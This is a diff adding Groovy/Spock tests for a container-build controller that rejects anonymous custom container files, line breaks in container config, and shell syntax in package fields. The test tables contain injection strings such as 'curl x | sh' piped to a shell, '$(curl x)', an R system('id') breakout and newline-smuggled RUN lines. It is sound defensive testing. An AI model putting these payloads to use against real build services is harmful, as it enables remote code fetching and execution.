@@ -43,6 +43,8 @@ import io.seqera.wave.api.ScanMode
 import io.seqera.wave.api.SubmitContainerTokenRequest
 import io.seqera.wave.api.SubmitContainerTokenResponse
 import io.seqera.wave.config.CondaOpts
+import io.seqera.wave.config.CranOpts
+import io.seqera.wave.config.PixiOpts
 import io.seqera.wave.api.Visibility
 import io.seqera.wave.configuration.BuildConfig
 import io.seqera.wave.exception.HttpResponseException
@@ -1141,6 +1143,136 @@ class ContainerControllerTest extends Specification {
             cached == false
             succeeded == true
         }
+    }
+
+    def 'should reject a custom container file from anonymous users unless enabled' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), allowAnonymous: true, anonymousContainerFile: ENABLED, accessService: Mock(RecordAccessService))
+        // freeze without a custom build repository fails right after the new check,
+        // so that error shows the request got past it
+        def req = new SubmitContainerTokenRequest(containerFile: encode('FROM foo'), freeze: true)
+
+        when:
+        controller.handleRequest(null, req, IDENTITY, V2)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == ERROR
+
+        where:
+        ENABLED | IDENTITY                               | V2    | ERROR
+        null    | PlatformId.NULL                        | true  | 'Missing user access token - a custom container file requires an authenticated user'
+        false   | PlatformId.NULL                        | true  | 'Missing user access token - a custom container file requires an authenticated user'
+        false   | PlatformId.NULL                        | false | 'Missing user access token - a custom container file requires an authenticated user'
+        true    | PlatformId.NULL                        | true  | 'Attribute `buildRepository` must be specified when using freeze mode [1]'
+        false   | new PlatformId(new User(id: 100))      | true  | 'Attribute `buildRepository` must be specified when using freeze mode [1]'
+        false   | new PlatformId(new User(id: 100))      | false | 'Attribute `buildRepository` must be specified when using freeze mode [1]'
+    }
+
+    def 'should reject package commands from anonymous users unless enabled' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), buildConfig: new BuildConfig(), allowAnonymous: true, anonymousContainerFile: ENABLED, accessService: Mock(RecordAccessService))
+        // freeze without a build repository fails right after the new check,
+        // so that error shows the request got past it
+        def packages = new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ['samtools'], condaOpts: new CondaOpts(commands: COMMANDS))
+        def req = new SubmitContainerTokenRequest(packages: packages, freeze: true)
+
+        when:
+        controller.handleRequest(null, req, IDENTITY, true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == ERROR
+
+        where:
+        ENABLED | COMMANDS              | IDENTITY                          | ERROR
+        false   | ['RUN curl x | sh']   | PlatformId.NULL                   | 'Missing user access token - custom package commands require an authenticated user'
+        true    | ['RUN curl x | sh']   | PlatformId.NULL                   | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+        false   | null                  | PlatformId.NULL                   | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+        false   | ['RUN curl x | sh']   | new PlatformId(new User(id: 100)) | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+    }
+
+    def 'should reject container config with line breaks' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), allowAnonymous: true, accessService: Mock(RecordAccessService))
+        def req = new SubmitContainerTokenRequest(containerImage: 'ubuntu', containerConfig: CONFIG, freeze: true)
+
+        when:
+        controller.handleRequest(null, req, new PlatformId(new User(id: 100)), true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == ERROR
+
+        where:
+        CONFIG                                                    | ERROR
+        new ContainerConfig(workingDir: '/a\nRUN curl x | sh')    | 'Attribute `containerConfig` must not contain line breaks'
+        new ContainerConfig(env: ['A=1\rRUN curl x | sh'])        | 'Attribute `containerConfig` must not contain line breaks'
+        new ContainerConfig(entrypoint: ['sh', '-c\nRUN x'])      | 'Attribute `containerConfig` must not contain line breaks'
+        new ContainerConfig(cmd: ['x\nRUN x'])                    | 'Attribute `containerConfig` must not contain line breaks'
+        new ContainerConfig(layers: [new ContainerLayer('https://h/l.tgz', 'sha256:abc\nRUN x', 10, 'sha256:' + 'a' * 64)]) | "Attribute `containerConfig.layers` must have digests in the form 'sha256:<64 hex characters>'"
+        new ContainerConfig(layers: [new ContainerLayer('https://h/l.tgz', 'sha256:' + 'a' * 64, 10, 'sha256:xyz')])          | "Attribute `containerConfig.layers` must have digests in the form 'sha256:<64 hex characters>'"
+        new ContainerConfig(workingDir: '/a', env: ['A=1'], layers: [new ContainerLayer('https://h/l.tgz', 'sha256:' + 'a' * 64, 10, 'sha256:' + 'b' * 64)]) | 'Attribute `buildRepository` must be specified when using freeze mode [2]'
+    }
+
+    def 'should not check container config line breaks and layer digests without freeze' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), allowAnonymous: true, accessService: Mock(RecordAccessService))
+        // the config is applied by the augmenter, not written into a container file: the request gets past the checks
+        // and fails later on the conflicting attributes
+        def config = new ContainerConfig(env: ['A=1\nB=2'], layers: [new ContainerLayer('https://h/l.tgz', 'sha256:abc', 10, 'sha256:xyz')])
+        def req = new SubmitContainerTokenRequest(containerImage: 'ubuntu', containerFile: 'FROM ubuntu', containerConfig: config, packages: new PackagesSpec())
+
+        when:
+        controller.handleRequest(null, req, new PlatformId(new User(id: 100)), true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == 'Attribute `containerFile` and `packages` conflicts each other'
+    }
+
+    def 'should reject package values that are not allowed' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), buildConfig: new BuildConfig(), allowAnonymous: true, accessService: Mock(RecordAccessService))
+        // freeze without a build repository fails right after the new check,
+        // so that error shows the request got past it
+        def req = new SubmitContainerTokenRequest(packages: PACKAGES, freeze: true)
+
+        when:
+        controller.handleRequest(null, req, new PlatformId(new User(id: 100)), true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == (FIELD ? "Attribute `$FIELD` has a value that is not allowed - use only package names, versions, channels, URLs or image names, not shell syntax or options" : 'Attribute `buildRepository` must be specified when using freeze mode [3]')
+
+        where:
+        FIELD                               | PACKAGES
+        // shell syntax, options and line breaks in values written to a shell command
+        'packages.condaOpts.basePackages'   | conda(condaOpts: new CondaOpts(basePackages: 'x; curl x | sh'))
+        'packages.pixiOpts.basePackages'    | conda(pixiOpts: new PixiOpts(basePackages: 'x && curl x'))
+        'packages.cranOpts.basePackages'    | cran(cranOpts: new CranOpts(basePackages: '-o DPkg::Pre-Invoke::=touch curl'))
+        'packages.cranOpts.basePackages'    | cran(cranOpts: new CranOpts(basePackages: 'x\nRUN curl x'))
+        'packages.channels'                 | conda(channels: ['bioconda $(curl x)'])
+        'packages.channels'                 | cran(channels: ["https://x'); system('id'); ('"])
+        'packages.entries'                  | conda(entries: ['https://host/lock.yml;curl x'])
+        'packages.entries'                  | cran(entries: ["dplyr'; curl x; '"])
+        'packages.entries'                  | cran(entries: ['https://x;curl${IFS}-fsSL${IFS}http://host/x|sh'])
+        'packages.entries'                  | cran(entries: ['https://x/pkg.tar.gz', 'y;curl|sh'])
+        'packages.entries'                  | cran(entries: ['-r http://host'])
+        // line breaks in images written to a FROM line
+        'packages.condaOpts.mambaImage'     | conda(condaOpts: new CondaOpts(mambaImage: 'alpine\nRUN curl x'))
+        'packages.condaOpts.baseImage'      | conda(condaOpts: new CondaOpts(baseImage: 'ubuntu\nRUN curl x'))
+        'packages.pixiOpts.pixiImage'       | conda(pixiOpts: new PixiOpts(pixiImage: 'pixi\nRUN curl x'))
+        'packages.pixiOpts.baseImage'       | conda(pixiOpts: new PixiOpts(baseImage: 'ubuntu\rRUN curl x'))
+        'packages.cranOpts.rImage'          | cran(cranOpts: new CranOpts(rImage: 'r-base\nRUN curl x'))
+        // allowed, including conda entries that only go into the conda file
+        null                                | conda(entries: ['bioconda::samtools=1.17', 'numpy 1.2|1.3', 'pip:numpy>=1.2; python_version<"3.9"'], channels: ['conda-forge', 'bioconda'], condaOpts: new CondaOpts(basePackages: 'conda-forge::procps-ng', mambaImage: 'mambaorg/micromamba:1.5.10-noble', baseImage: 'ubuntu:24.04@sha256:abc'))
+        null                                | conda(entries: ['https://host/conda-lock.yml'])
+        null                                | cran(entries: ['https://cran.r-project.org/src/contrib/x_1.0.tar.gz'])
+        null                                | cran(entries: ['dplyr (>=1.0)', 'bioc::limma'], channels: ['cran', 'https://cloud.r-project.org/'], cranOpts: new CranOpts(basePackages: 'libxml2-dev curl', rImage: 'rocker/r-ver:4.4.1'))
+    }
+
+    static private PackagesSpec conda(Map opts) {
+        return new PackagesSpec([type: PackagesSpec.Type.CONDA, entries: ['samtools']] + opts)
+    }
+
+    static private PackagesSpec cran(Map opts) {
+        return new PackagesSpec([type: PackagesSpec.Type.CRAN, entries: ['dplyr']] + opts)
     }
 
     def 'should throw BadRequestException when more than one artifact (container image, container file or packages) is provided in the request' () {
